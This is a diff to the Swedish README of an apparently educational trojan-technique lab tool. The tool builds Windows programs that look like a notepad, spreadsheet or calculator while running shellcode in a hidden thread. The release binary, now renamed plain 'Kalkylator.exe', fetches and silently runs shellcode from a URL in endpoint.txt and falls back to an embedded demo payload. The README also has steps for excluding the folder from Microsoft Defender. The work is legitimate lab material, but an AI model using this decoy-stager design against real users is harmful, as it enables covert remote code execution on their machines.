@@ -24,7 +24,7 @@ Språk: [English](README.md) | **Svenska**
 > [!WARNING]
 > **Endast för isolerad labbmiljö.** NorthDetect Loader bygger ett program som visar ett vanligt fönster medan dold kod körs i bakgrunden. Det är tekniken en trojan använder. Kör det bara på system du äger, eller där du har skriftligt tillstånd. Att lura någon att köra en dold last är olovlig åtkomst till en dator, oavsett avsikten.
 >
-> Demolasten är ofarlig: den öppnar bara Kalkylatorn. Microsoft Defender känner ändå igen den som `Trojan:Win64/Meterpreter.E` i ett program som innehåller den. Verktyget försöker inte smita förbi antivirus, och det är inte byggt för det. Releasens program, `Kalkylator-endpoint.exe`, innehåller ingen last: det öppnar ett eget kalkylatorfönster, läser adressen till en REST-endpoint från `endpoint.txt` bredvid sig, ber endpointen om shellcoden och kör svaret, varje gång det startar.
+> Demolasten är ofarlig: den öppnar bara Kalkylatorn. Microsoft Defender känner ändå igen den som `Trojan:Win64/Meterpreter.E` i ett program som innehåller den. Verktyget försöker inte smita förbi antivirus, och det är inte byggt för det. Releasens program, `Kalkylator.exe`, öppnar ett eget kalkylatorfönster och kör shellcode varje gång det startar: shellcoden från en REST-endpoint vars adress står i `endpoint.txt` bredvid det, eller, när ingen endpoint svarar, demolasten som finns i filen.
 
 ## Innehåll
 
@@ -46,13 +46,13 @@ Språk: [English](README.md) | **Svenska**
 
 NorthDetect Loader är en byggare för utbildning. Från en C-källfil skapar den ett 64-bitars Windows-program som ser ut och fungerar som ett vanligt program: ett anteckningsblock, ett kalkylark eller en kalkylator. Fönstret fungerar. Man kan skriva i det, använda dess menyer eller räkna.
 
-Samtidigt kör programmet en last (shellcode) i en egen tråd, som användaren inte ser. Utan `--payload` är det projektets demolast: Kalkylatorn öppnas och mer händer inte. I ett isolerat labb kan `--payload` ge en egen lastfil, och `--endpoint` kan ange en REST-endpoint: programmet som byggs med `--endpoint` innehåller ingen last alls. När det startar läser det endpointens adress från `endpoint.txt` bredvid sig, frågar endpointen med Windows egna WinHTTP, läser shellcoden ur JSON-fältet `payload` och kör den. Releasen innehåller det enda programmet, `Kalkylator-endpoint.exe`: en ändrad rad i `endpoint.txt` pekar det mot en annan endpoint, utan ett nytt bygge.
+Samtidigt kör programmet en last (shellcode) i en egen tråd, som användaren inte ser. Utan `--payload` är det projektets demolast: Kalkylatorn öppnas och mer händer inte. I ett isolerat labb kan `--payload` ge en egen lastfil, och `--endpoint` kan ange en REST-endpoint: när programmet startar läser det endpointens adress från `endpoint.txt` bredvid sig, frågar endpointen med Windows egna WinHTTP och kör shellcoden ur JSON-fältet `payload`. När ingen endpoint svarar kör det demolasten som finns i filen. Releasen innehåller bara det programmet, `Kalkylator.exe`: en ändrad rad i `endpoint.txt` pekar det mot en annan endpoint, utan ett nytt bygge.
 
-**Vad du ser, och när.** Programmet öppnar sitt eget kalkylatorfönster, som fungerar. Windows egna Kalkylatorn är lastens verk, och lasten körs bara när endpointen svarar: **starta referensendpointen först** (`python endpoint_server.py`, se [Installation](#installation)). Utan den öppnas kalkylatorfönstret och mer händer inte, och programmet säger ingenting.
+**Vad du ser.** Programmet öppnar sitt eget kalkylatorfönster, som fungerar, och Windows egna Kalkylatorn öppnas också: det är lasten, körd i bakgrunden. **Var lasten kommer ifrån** beror på endpointen: med en endpoint som svarar hämtar programmet shellcoden från den, utan en kör det demolasten som finns i filen. Uppgiften handlar om endpointen, så **starta referensendpointen** (`python endpoint_server.py`, se [Installation](#installation)) för att se hämtningen. Programmet säger ingenting om vilken av de två som kördes; raden i endpointens eget fönster är det enda tecknet.
 
 Programmen har utseendet hos ett aktuellt Windows-program: Windows tema, systemteckensnittet, en egen ikon, en menyrad vars kommandon fungerar och en statusrad.
 
-Projektet hette tidigare **Decoy Loader Lab**. Version 0.1.0 ändrade namnet, dokumentationen och paketnamnet till NorthDetect Loader. Version 0.2.0 ändrade fönstrens utseende och tog bort textredigeraren som en tredje programtyp. Lasten och sättet den startas på ändrades inte i någon version. Version 0.2.0 har också `--endpoint`: det byggda programmet hämtar lasten från en REST-endpoint när det startar, och läser endpointens adress från `endpoint.txt`. Under den sena kvällen 2026-12-15 gick releasen över till ett enda program, `Kalkylator-endpoint.exe`, med kalkylatorn som fönster.
+Projektet hette tidigare **Decoy Loader Lab**. Version 0.1.0 ändrade namnet, dokumentationen och paketnamnet till NorthDetect Loader. Version 0.2.0 ändrade fönstrens utseende och tog bort textredigeraren som en tredje programtyp. Lasten och sättet den startas på ändrades inte i någon version. Version 0.2.0 har också `--endpoint`: det byggda programmet hämtar lasten från en REST-endpoint när det startar, och läser endpointens adress från `endpoint.txt`. Den 2026-12-15 gick releasen över till ett enda program, med kalkylatorn som fönster; sedan 2026-12-16 heter det `Kalkylator.exe`, och det kör demolasten i filen när ingen endpoint svarar.
 
 ### Komponenter och operativsystem
 
@@ -63,26 +63,26 @@ Projektet har flera delar som är lätta att blanda ihop:
 | **Byggaren** (`build_loader.py`) | Ett Pythonprogram som kompilerar Windows-program från en C-fil | På maskinen där du bygger, med Python och MinGW-w64 |
 | **Byggarens fönster** | Samma byggare med ett litet fönster där du väljer skal, filnamn, last och ikon. Det öppnas när `build_loader.py` startas utan argument | På samma maskiner. Det behöver Tkinter |
 | **Referensendpointen** (`endpoint_server.py`) | En liten HTTP-server på Pythons standardbibliotek som svarar med demolasten som JSON. Det är den endpointprogrammet talar med | På byggmaskinen eller i labbet. Den behöver bara Python |
-| **Windows-programmen** | Det byggaren skapar: 64-bitars Windows-program i tre skal, ett anteckningsblock, ett kalkylark och en kalkylator. Med demolasten är de `Anteckningar.exe`, `Kalkylark.exe` och `Kalkylator.exe`; med `--endpoint` releaseprogrammet `Kalkylator-endpoint.exe`. Mappen `windows` i repot innehåller samma fyra filer som releasepaketet: `Kalkylator-endpoint.exe`, `endpoint.txt`, `Readme.txt` och `SHA256SUMS` | Bara på Windows |
-| **Endpointprogrammet** (`Kalkylator-endpoint.exe`) | Ett program byggt med `--endpoint`: kalkylatorfönstret, ingen last i filen. Vid varje start läser det adressen från `endpoint.txt` bredvid sig, frågar den endpointen och kör det som kommer tillbaka: med referensendpointen öppnas Windows egna Kalkylatorn. Som det levereras innehåller filen `http://127.0.0.1:8000/payload`. Det är det enda programmet i releasen | Bara på Windows, med en endpoint som svarar. **Lasten har inte setts köras ännu:** starta endpointen först |
+| **Windows-programmen** | Det byggaren skapar: 64-bitars Windows-program i tre skal, ett anteckningsblock, ett kalkylark och en kalkylator. Med demolasten är de `Anteckningar.exe`, `Kalkylark.exe` och `Kalkylator.exe`; releaseprogrammet är `Kalkylator.exe` byggt med `--endpoint`. Mappen `windows` i repot innehåller samma fyra filer som releasepaketet: `Kalkylator.exe`, `endpoint.txt`, `Readme.txt` och `SHA256SUMS` | Bara på Windows |
+| **Endpointprogrammet** (`Kalkylator.exe`) | Ett program byggt med `--endpoint`: kalkylatorfönstret. Vid varje start läser det adressen från `endpoint.txt` bredvid sig, frågar den endpointen och kör det som kommer tillbaka; när ingen endpoint svarar kör det demolasten som finns i filen. Windows egna Kalkylatorn öppnas i båda fallen. Som det levereras innehåller filen `http://127.0.0.1:8000/payload`. Det är det enda programmet i releasen | Bara på Windows. **Har inte setts köras ännu:** varken hämtningen eller reservlasten har körts på Windows |
 | **Referensprogram** (`--reference`) | Samma tre fönster, byggda utan last: ingen shellcode och ingen lasttråd. De används i exemplen och för att testa gränssnittet | Byggs var som helst, körs på Windows |
 | **Gränssnittstestet** (`ui_probe.exe`) | Ett litet program som startar ett referensprogram och kontrollerar dess fönster: titel, menyer, snabbtangenter, statusrad, ikon, layout och skala, och för kalkylatorn dess uträkningar | På Windows, tillsammans med referensprogrammen |
-| **Windows-arbetsflödet** (`.github/workflows/windows-reference.yml`) | Ett arbetsflöde för GitHub Actions: på en Windows-runner kör det testerna utan last, båda paketen med sina kontrollsummor och gränssnittstestet | På en Windows-runner hos GitHub. **Kördes tio gånger 2026-12-15; den sista körningen godkände alla steg.** Det startar bara för hand |
-| **Endpoint-arbetsflödet** (`.github/workflows/windows-endpoint.yml`) | Ett andra arbetsflöde, förberett för endpointprogrammet | Förberett, inte kört. Det väntar på ägaren |
+| **Windows-arbetsflödet** (`.github/workflows/windows-reference.yml`) | Ett arbetsflöde för GitHub Actions: på en Windows-runner kör det testerna utan last, båda paketen med sina kontrollsummor och gränssnittstestet | På en Windows-runner hos GitHub. **Kördes tio gånger 2026-12-15 och två gånger 2026-12-16; den sista körningen godkände alla steg.** Det startar bara för hand |
+| **Endpoint-arbetsflödet** (`.github/workflows/windows-endpoint.yml`) | Ett andra arbetsflöde, förberett för endpointprogrammet | Förberett, inte kört. Sedan reservlasten finns skulle det köra demolasten på runern om hämtningen misslyckades, så det väntar på ägarens uttrykliga beslut |
 
 Vad som stöds, och vad som är verifierat:
 
 | Del | Linux | Windows | macOS |
 | --- | --- | --- | --- |
 | Byggaren, kommandorad | Testat och stöds | Kommandoraden: testad på en Windows-runner hos GitHub (Windows Server 2025). Fönstret: förväntas fungera, inte testat | Okänt |
-| Last från en REST-endpoint (`--endpoint`), `endpoint.txt` och referensendpointen | Testat och stöds: bygget, testerna av JSON-fältet, base64 och raden i `endpoint.txt` | Testerna av JSON-fältet, base64 och `endpoint.txt`, och bygget, godkändes på en Windows-runner hos GitHub. **Endpointprogrammet självt har inte setts fungera på Windows:** ägaren öppnade det tidigare bygget 2026-12-15, fönstret öppnades och ingen Kalkylator. I den sista av de två försöken kördes inte endpointen; orsaken till det första är inte fastställd | Ej kört |
+| Last från en REST-endpoint (`--endpoint`), `endpoint.txt` och referensendpointen | Testat och stöds: bygget, testerna av JSON-fältet, base64 och raden i `endpoint.txt` | Testerna av JSON-fältet, base64 och `endpoint.txt`, och bygget, godkändes på en Windows-runner hos GitHub. **Endpointprogrammet självt har inte setts köras på Windows:** ägaren öppnade det tidigare bygget, utan reservlast, 2026-12-15; fönstret öppnades och ingen Kalkylator. Den andra gången kördes inte endpointen; orsaken till den första är inte fastställd | Ej kört |
 | Byggarens fönster | Testat på Linux, på virtuell display | Förväntas fungera, inte testat | Okänt |
 | Bannern, färgerna och hjälpmenyn på kommandoraden | Testat: texten, bredderna 40, 60 och 80, färgkoderna i en pseudoterminal | Texten och färgläget: testat på en Windows-runner hos GitHub. **Färgerna i sig är inte verifierade:** Windows Terminal, PowerShell och cmd har inte setts | Ej kört |
-| Automatiserade tester (`pytest`) | 76 godkända, 3 hoppade över. De tre är gränssnittstesten: de kräver Windows | 70 godkända på en Windows-runner hos GitHub, de tre gränssnittstesten bland dem. Testerna med last kördes inte | Ej kört |
+| Automatiserade tester (`pytest`) | 76 godkända, 3 hoppade över. De tre är gränssnittstesten: de kräver Windows | 69 godkända på en Windows-runner hos GitHub, de tre gränssnittstesten bland dem. De tio testerna med last kördes inte | Ej kört |
 | Bygga releasepaketen | Testat och stöds | Båda paketen: testat på en Windows-runner hos GitHub | Ej kört |
-| Windows-programmen, referensprogrammen och endpointprogrammet | Kan inte köras: det är Windows-program | Referensprogrammen, anteckningsblocket, kalkylarket och kalkylatorn, kördes på en Windows-runner hos GitHub (Windows Server 2025): fönster, menyer, statusrad, ikon, layout, Om-rutan och kalkylatorns uträkningar. Ägaren startade de två demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15: **båda öppnar Kalkylatorn.** Inget annat från den körningen är rapporterat; byggaren skapar dem fortfarande, releasen innehåller dem inte. Endpointprogrammet: ägaren öppnade det tidigare bygget 2026-12-15, fönstret öppnades och ingen Kalkylator. I den sista av de två försöken kördes inte endpointen; orsaken till det första är inte fastställd | Kan inte köras |
+| Windows-programmen, referensprogrammen och endpointprogrammet | Kan inte köras: det är Windows-program | Referensprogrammen, anteckningsblocket, kalkylarket och kalkylatorn, kördes på en Windows-runner hos GitHub (Windows Server 2025): fönster, menyer, statusrad, ikon, layout, Om-rutan och kalkylatorns uträkningar. Ägaren startade de två demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15: **båda öppnar Kalkylatorn.** Inget annat från den körningen är rapporterat; byggaren skapar dem fortfarande, releasen innehåller dem inte. Endpointprogrammet: har inte setts köras. Ägaren öppnade det tidigare bygget, utan reservlast, 2026-12-15; fönstret öppnades och ingen Kalkylator. Den andra gången kördes inte endpointen | Kan inte köras |
 | Gränssnittstestet | Inte aktuellt | **Godkänt** på en Windows-runner hos GitHub: 24, 21 och 30 kontroller, 0 misslyckade, vid 96 DPI | Inte aktuellt |
-| Windows-tester på en Windows-runner hos GitHub | Inte aktuellt | **Kördes tio gånger 2026-12-15.** Den sista körningen, [49644721745](https://github.com/jennie-cyber/northdetect-loader/actions/runs/49644721745) på commit `24ee4b1`, godkände alla steg med 70 tester. Den nionde körningen misslyckades med en kontroll i kalkylatorns gränssnittstest; testet och en marginal på två pixlar rättades. Båda paketens kontrollsummor stämde och gränssnittstestet godkändes för de tre referensprogrammen. Arbetsflödet startar bara för hand | Inte aktuellt |
+| Windows-tester på en Windows-runner hos GitHub | Inte aktuellt | **Kördes tio gånger 2026-12-15 och två gånger 2026-12-16.** Den sista körningen, [49767184399](https://github.com/jennie-cyber/northdetect-loader/actions/runs/49767184399) på commit `53e968f`, godkände alla steg med 69 tester. Den första körningen 2026-12-16 avbröts: den hade startat på den föregående commiten. Referenspaketets kontrollsummor stämde och gränssnittstestet godkändes för de tre referensprogrammen. Arbetsflödet startar bara för hand | Inte aktuellt |
 
 Verifierad kompatibilitet är exakt vad tabellerna säger: Linux (Kali) med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47, och en Windows-runner hos GitHub (Windows Server 2025) med Python 3.14.10, MinGW-w64 GCC 15.2.0 och GNU windres 2.46.0, för allt utom testerna med last, demonstrationsprogrammen och endpointprogrammet. Beroenden och versioner finns under [systemkrav](#systemkrav), gränserna under [begränsningar](#begränsningar), och varje enskild kontroll med sitt resultat i [docs/test-matrix.md](docs/test-matrix.md).
 
@@ -138,7 +138,7 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 
 - Välj ett av tre skal, ett anteckningsblock, ett kalkylark eller en kalkylator, och ett filnamn. Namnet måste sluta med `.exe`, vara 1 till 40 tecken och inte vara ett reserverat Windows-enhetsnamn som `CON` eller `NUL`.
 - Använd demolasten `src/payload_demo.h`, eller en egen rå lastfil (`.bin`) i labbet. Filens bytes bäddas in oförändrade.
-- Bygg med `--endpoint` ett program som inte innehåller någon last: det hämtar shellcoden från en REST-endpoint när det startar. Adressen du anger är reservadressen: programmet läser `endpoint.txt` bredvid sig först.
+- Bygg med `--endpoint` ett program som ber en REST-endpoint om shellcoden när det startar och kör det som kommer tillbaka. Adressen du anger är reservadressen: programmet läser `endpoint.txt` bredvid sig först. När ingen endpoint svarar kör demolasten i filen.
 - Bygg en referensversion med `--reference`: samma fönster utan någon last.
 - Lägg till en egen ikon (`.ico`). Utan egen ikon används skalets egen.
 - Ger varje program applikationsmanifestet och versionsinformationen.
@@ -158,12 +158,12 @@ En del av uppgiftens exempel är **inte** implementerad: att komma in i datorn h
 - I kalkylatorskalet: en display och tjugo tangenter. De fyra räknesätten med decimaltecken, C, CE, backsteg och tecken, och samma tangenter på tangentbordet.
 - Windows eget teckensnitt för texten i fönstret.
 - Lasten körs i en egen tråd och startar före fönstret skapas.
-- Med `--endpoint`: lasttråden läser adressen från `endpoint.txt` bredvid programmet (adressen från bygget när filen saknas eller är ogiltig), hämtar shellcoden från den REST-endpointen med WinHTTP när programmet startar; en misslyckad hämtning är tyst och fönstret står kvar.
+- Med `--endpoint`: lasttråden läser adressen från `endpoint.txt` bredvid programmet (adressen från bygget när filen saknas eller är ogiltig), hämtar shellcoden från den REST-endpointen med WinHTTP när programmet startar och kör den. När ingenting hämtas kör tråden demolasten i filen, tyst.
 - Programmet skriver inga filer, ändrar ingen registerinställning, installerar inget som överlever en omstart och ber inte om administratörsrättigheter. Endpointprogrammet läser en fil, `endpoint.txt`, och öppnar en anslutning när det startar. Ett program byggt utan `--endpoint` läser ingen fil och öppnar ingen anslutning.
 
 **Releasepaket** (`make_release.py`):
 
-- `python3 make_release.py`: en ZIP med endpointprogrammet `Kalkylator-endpoint.exe`, `endpoint.txt`, en `Readme.txt` och `SHA256SUMS`.
+- `python3 make_release.py`: en ZIP med endpointprogrammet `Kalkylator.exe`, `endpoint.txt`, en `Readme.txt` och `SHA256SUMS`.
 - `python3 make_release.py --reference`: en ZIP med de tre referensprogrammen, gränssnittstestet `ui_probe.exe`, en `Readme.txt` och `SHA256SUMS`.
 
 ### NorthDetect Toolkit
@@ -241,11 +241,11 @@ Det färdigbyggda programmet finns i versionshanteringen: det ligger i `windows/
 | System | Uppgift | Status | Behövs |
 | --- | --- | --- | --- |
 | Linux (Debian, Ubuntu, Kali) | Bygga | Testat och stöds | `python3`, `gcc-mingw-w64-x86-64`, `python3-tk` för fönstret. Inget Python-paket utöver standardbiblioteket |
-| Windows | Köra ett byggt program | Referensprogrammen kördes på Windows Server 2025. Demonstrationsprogrammen, som byggaren fortfarande skapar: startade av ägaren på en Windows-maskin 2026-12-15, båda öppnar Kalkylatorn. Endpointprogrammet: öppnat två gånger av ägaren 2026-12-15, fönstret öppnades och ingen Kalkylator; den sista gången kördes inte endpointen | Inget. 64-bitars Windows 10 eller senare. `Kalkylator-endpoint.exe` behöver också en endpoint som svarar: referensendpointen behöver Python 3, på samma maskin eller på en annan maskin i labbet |
-| Windows | Bygga och köra de automatiserade testerna | Testat på en Windows-runner hos GitHub: de 70 testerna utan last. Inte testat på ett Windows 10- eller 11-skrivbord | Python 3.11 eller senare med Tk, och MinGW-w64, till exempel w64devkit eller MSYS2. Inget Python-paket utöver standardbiblioteket |
+| Windows | Köra ett byggt program | Referensprogrammen kördes på Windows Server 2025. Demonstrationsprogrammen, som byggaren fortfarande skapar: startade av ägaren på en Windows-maskin 2026-12-15, båda öppnar Kalkylatorn. Endpointprogrammet: har inte setts köras. Ägaren öppnade det tidigare bygget, utan reservlast, två gånger 2026-12-15; fönstret öppnades och ingen Kalkylator, den andra gången med endpointen som inte kördes | Inget. 64-bitars Windows 10 eller senare. För att se lasten komma från en endpoint behöver referensendpointen Python 3, på samma maskin eller på en annan maskin i labbet |
+| Windows | Bygga och köra de automatiserade testerna | Testat på en Windows-runner hos GitHub: de 69 testerna utan last. Inte testat på ett Windows 10- eller 11-skrivbord | Python 3.11 eller senare med Tk, och MinGW-w64, till exempel w64devkit eller MSYS2. Inget Python-paket utöver standardbiblioteket |
 | macOS | Bygga | Okänt | MinGW-w64 måste installeras separat |
 
-Verifierat på Linux med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47. Att bygga är testat på en Windows-runner hos GitHub (Windows Server 2025) med de 70 tester som inte behöver last; på ett Windows-skrivbord och på macOS är det otestat. Byggaren och referensendpointen behöver ingenting utöver Pythons standardbibliotek och Tk. Referensprogrammen, som har samma fönster som demonstrationsprogrammen, kördes där. Ägaren startade båda demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15, och båda öppnade Kalkylatorn; inget annat från den körningen är rapporterat. Den enkla konsolloadern med samma last körde på Windows 2026-12-06. Endpointprogrammet har inte setts fungera någonstans: ägaren öppnade det tidigare bygget 2026-12-15, fönstret öppnades och ingen Kalkylator.
+Verifierat på Linux med Python 3.14.10, MinGW-w64 GCC 16 och GNU windres 2.47. Att bygga är testat på en Windows-runner hos GitHub (Windows Server 2025) med de 69 tester som inte behöver last; på ett Windows-skrivbord och på macOS är det otestat. Byggaren och referensendpointen behöver ingenting utöver Pythons standardbibliotek och Tk. Referensprogrammen, som har samma fönster som demonstrationsprogrammen, kördes där. Ägaren startade båda demonstrationsprogrammen med lasten på en Windows-maskin 2026-12-15, och båda öppnade Kalkylatorn; inget annat från den körningen är rapporterat. Den enkla konsolloadern med samma last körde på Windows 2026-12-06. Endpointprogrammet har inte setts köras någonstans, varken med en endpoint som svarar eller utan en.
 
 ## Installation
 
@@ -253,24 +253,28 @@ Byggaren är ett Pythonprogram och behöver ingen installation: hämta projektet
 
 ### Windows: det färdigbyggda kalkylatorprogrammet
 
-Klicka på den gröna knappen **Code** på repots sida och sedan på **Download ZIP**. ZIP-filen innehåller en mapp, `northdetect-loader-main`. Packa upp den och öppna mappen `windows` i den: den innehåller `Kalkylator-endpoint.exe` med `endpoint.txt`.
+Klicka på den gröna knappen **Code** på repots sida och sedan på **Download ZIP**. ZIP-filen innehåller en mapp, `northdetect-loader-main`. Packa upp den och öppna mappen `windows` i den: den innehåller `Kalkylator.exe` med `endpoint.txt`.
 
-`Kalkylator-endpoint.exe` är kalkylatorn, utan någon last i filen. Det läser sin adress från `endpoint.txt` vid varje start; som det levereras innehåller filen `http://127.0.0.1:8000/payload`.
+`Kalkylator.exe` är kalkylatorn. Vid varje start läser den sin adress från `endpoint.txt`; som det levereras innehåller filen `http://127.0.0.1:8000/payload`. Den ber den endpointen om sin last och kör det som kommer tillbaka. När ingen endpoint svarar kör den demolasten som finns i filen. Så dess kalkylatorfönster öppnas och Windows Kalkylatorn öppnas, varje gång.
 
-1. **Starta referensendpointen först**, på samma maskin, med Python 3: `python endpoint_server.py`. Låt dess fönster stå öppet.
-2. **Dubbelklicka på `Kalkylator-endpoint.exe`.** Dess kalkylatorfönster öppnas och fungerar.
-3. **Titta på båda fönstren.** Endpointens fönster visar `[INFO ] 127.0.0.1 GET /payload 200`. Sedan öppnas Windows egna Kalkylatorn: det är lasten, hämtad från endpointen och körd i bakgrunden.
+För att se lasten komma **från endpointen**:
 
-**Lasten har inte setts köras ännu.** Ägaren öppnade det tidigare bygget 2026-12-15, två gånger: fönstret öppnades och ingen Kalkylator, och den andra gången kördes inte endpointen. Utan svar från endpointen öppnas kalkylatorfönstret och mer händer inte, och programmet säger ingenting.
+1. **Starta referensendpointen**, på samma maskin, med Python 3: `python endpoint_server.py`. Låt dess fönster stå öppet.
+2. **Dubbelklicka på `Kalkylator.exe`.** Dess kalkylatorfönster öppnas och fungerar.
+3. **Titta på båda fönstren.** Endpointens fönster visar `[INFO ] 127.0.0.1 GET /payload 200`, och Windows Kalkylatorn öppnas: det är lasten, hämtad från endpointen och körd i bakgrunden.
+
+Utan endpointen händer samma sak, utom raden: lasten kom från filen. Programmet självt säger ingenting om vilken av de två som kördes.
+
+**Inget av dem har setts köras på Windows ännu.** Ägaren öppnade det tidigare bygget, som inte hade någon reservlast, 2026-12-15: fönstret öppnades och ingen Kalkylator. Den andra gången kördes inte endpointen.
 
 | Fil i mappen `windows` | Vad den är |
 | --- | --- |
-| `Kalkylator-endpoint.exe` | Kalkylatorn, utan last i filen: det läser adressen från `endpoint.txt` och hämtar lasten från den endpointen när det startar |
+| `Kalkylator.exe` | Kalkylatorn. Den läser adressen från `endpoint.txt`, ber den endpointen om lasten och kör den; utan svar kör den demolasten i filen |
 | `endpoint.txt` | Adressen programmet frågar, en rad. Som det levereras `http://127.0.0.1:8000/payload`; ändra raden för en annan endpoint |
 | `Readme.txt` | En kort text för den som får mappen på egen hand |
 | `SHA256SUMS` | SHA-256 för programmet och för `endpoint.txt` som det levereras |
 
-Microsoft Defender har tagit bort program som innehåller demolasten om inte deras mapp var undantagen först. Om den tar bort `Kalkylator-endpoint.exe` är inte känt. Följ därför steg 3 i [Verifierade ofarliga användningsexempel](#verifierade-ofarliga-användningsexempel) från dess andra punkt: undanta mappen först och packa upp sedan.
+Microsoft Defender tar bort program som innehåller demolasten om inte deras mapp undantas först. `Kalkylator.exe` innehåller den: räkna med detsamma. Följ därför steg 3 i [Verifierade ofarliga användningsexempel](#verifierade-ofarliga-användningsexempel) från dess andra punkt: undanta mappen först och packa upp sedan.
 
 I PowerShell är samma nedladdning:
 
@@ -302,7 +306,7 @@ sha256sum -c SHA256SUMS
 Utdata:
 
 ```text
-Kalkylator-endpoint.exe: OK
+Kalkylator.exe: OK
 endpoint.txt: OK
 ```
 
@@ -349,9 +353,9 @@ Ett program byggt utan `--endpoint` gör två saker samtidigt:
    5. Om lasten återvänder frigörs minnet med `VirtualFree`. Demolasten avslutar i stället sin egen tråd, så dess minne ligger kvar tills programmet avslutas.
 2. **Fönstret öppnas** och står kvar tills användaren stänger det: en menyrad, skalets innehåll och en statusrad. När fönstret stängs avslutas programmet.
 
-Ett referensprogram gör bara det andra. Ett endpointprogram gör det första med bytes som hämtas när det startar; misslyckas hämtningen gör det bara det andra, tyst. Se [Vad endpointprogrammet gör när det startar](#vad-endpointprogrammet-gör-när-det-startar).
+Ett referensprogram gör bara det andra. Ett endpointprogram gör det första med bytes som hämtas när det startar; hämtas ingenting gör det det med demolasten i filen, tyst. Se [Vad endpointprogrammet gör när det startar](#vad-endpointprogrammet-gör-när-det-startar).
 
-Programmets egen kod startar aldrig ett program: dess importtabell har ingen `WinExec`, ingen `CreateProcess` och ingen `ShellExecute`. Kalkylatorn startas av shellcoden själv, som slår upp `WinExec` vid körning. I vart och ett av de två programmen förekommer `calc.exe` en gång, inom lastens 296 bytes. Detsamma gäller endpointprogrammet: dess egen kod startar inget program, och `calc.exe` förekommer inte alls i den filen, eftersom shellcoden kommer från endpointen.
+Programmets egen kod startar aldrig ett program: dess importtabell har ingen `WinExec`, ingen `CreateProcess` och ingen `ShellExecute`. Kalkylatorn startas av shellcoden själv, som slår upp `WinExec` vid körning. I vart och ett av de två programmen förekommer `calc.exe` en gång, inom lastens 296 bytes. Detsamma gäller endpointprogrammet: dess egen kod startar inget program. `calc.exe` förekommer en gång också i det, inuti demolasten som det innehåller som reservlast.
 
 ```mermaid
 flowchart TD
@@ -373,7 +377,7 @@ Byggaren ger varje skal ett fungerande fönster. Releasen innehåller bara endpo
 | --- | --- | --- | --- |
 | `notes` | `Anteckningar.exe` | Ett textfält | Skriv text på flera rader. Menyerna **Arkiv**, **Redigera**, **Visa** och **Hjälp**; snabbtangenterna Ctrl+N, Ctrl+Z, Ctrl+X, Ctrl+C, Ctrl+V och Ctrl+A. Statusraden visar rad, kolumn och antal tecken |
 | `sheet` | `Kalkylark.exe` | Namnruta, formelrad och tabell | Klicka på en rad, så visar formelraden och statusraden den. **Kopiera rad** (Ctrl+C) kopierar raden till Urklipp. Menyerna **Arkiv**, **Redigera**, **Visa** och **Hjälp** |
-| `calc` | `Kalkylator.exe`, `Kalkylator-endpoint.exe` | En display och tjugo tangenter | De fyra räknesätten med decimaltecken, C, CE, backsteg och tecken; samma tangenter på tangentbordet. Menyerna **Arkiv**, **Redigera** (Kopiera resultat), **Visa** och **Hjälp**. Statusraden visar uttrycket |
+| `calc` | `Kalkylator.exe` | En display och tjugo tangenter | De fyra räknesätten med decimaltecken, C, CE, backsteg och tecken; samma tangenter på tangentbordet. Menyerna **Arkiv**, **Redigera** (Kopiera resultat), **Visa** och **Hjälp**. Statusraden visar uttrycket |
 
 Alla menykommandon gör det de säger. Inget öppnar eller sparar en fil. **Hjälp → Om** säger vad programmet är: en utbildningsdemo från NorthDetect Loader.
 
@@ -443,7 +447,7 @@ Programmet har inga egna korta flaggor. `-h` är den korta formen av `--help`, s
 |  | `--skin` | Vilket program fönstret ser ut som | sträng, ett val | nej | `notes` | `notes`, `sheet`, `calc` |
 |  | `--out` | Sökväg till programmet som ska byggas | sökväg | nej | Skalets namn i den aktuella mappen: `Anteckningar.exe`, `Kalkylark.exe` eller `Kalkylator.exe`; med `--reference` samma namn med `-reference` | Ett filnamn som slutar med `.exe` och är 1 till 40 tecken: först en bokstav eller en siffra, sedan bokstäver, siffror, mellanslag, `-` och `_`; inte ett reserverat Windows-enhetsnamn |
 |  | `--payload` | Rå shellcode i en `.bin`-fil, bara för labbet. Utan den används demolasten | sökväg | nej | `src/payload_demo.h` | En `.bin`-fil som finns och inte är tom: x64-shellcode i rått format som avslutar sin egen tråd |
-|  | `--endpoint` | En REST-endpoint som svarar med JSON: shellcoden i fältet `payload`, i base64. Det byggda programmet innehåller ingen last. Det läser adressen från `endpoint.txt` bredvid sig vid varje start, och använder den här adressen när den filen saknas eller är ogiltig. Bara för labbet | sträng, en adress | nej | inget: då gäller `--payload`, eller demolasten | Börjar med `http://` eller `https://` och har en värd och en port som är ett tal; högst 2048 tecken, bara ASCII, inga blanksteg, citattecken eller omvända snedstreck; inte tillsammans med `--payload` eller `--reference` |
+|  | `--endpoint` | En REST-endpoint som svarar med JSON: shellcoden i fältet `payload`, i base64. Det byggda programmet läser adressen från `endpoint.txt` bredvid sig vid varje start, och använder den här adressen när den filen saknas eller är ogiltig. När ingen endpoint svarar kör demolasten i filen. Bara för labbet | sträng, en adress | nej | inget: då gäller `--payload`, eller demolasten | Börjar med `http://` eller `https://` och har en värd och en port som är ett tal; högst 2048 tecken, bara ASCII, inga blanksteg, citattecken eller omvända snedstreck; inte tillsammans med `--payload` eller `--reference` |
 |  | `--icon` | `.ico`-fil som programmets ikon | sökväg | nej | Skalets egen ikon, `src/icons/<skin>.ico` | En `.ico`-fil som finns |
 |  | `--reference` | Bygger referensversionen: samma fönster utan last och shellcode | boolesk flagga | nej | av | på, av |
 |  | `--lang` | Språk i hjälpmenyn och meddelandena | sträng, ett val | nej | `en` | `en`, `sv` |
@@ -537,13 +541,13 @@ Det användaren ser, för kommandon som inte kan bygga. Bannern skrivs ut på st
 | `python3 build_loader.py --skin notes --endpoint http://:8000/payload --out x.exe` | `[FAIL ] Endpointen måste vara en http://- eller https://-adress med en värd: http://:8000/payload` |
 | `python3 build_loader.py --skin notes --endpoint "http://127.0.0.1:8000/a b" --out x.exe` | `[FAIL ] Endpointens adress får vara högst 2048 tecken, bara ASCII och inga blanksteg, citattecken eller omvända snedstreck.` |
 
-En endpoint som inte kan nås, som svarar med en annan status än 200, eller som svarar utan JSON och fältet `payload`, är inte längre ett fel hos byggaren: se nästa avsnitt.
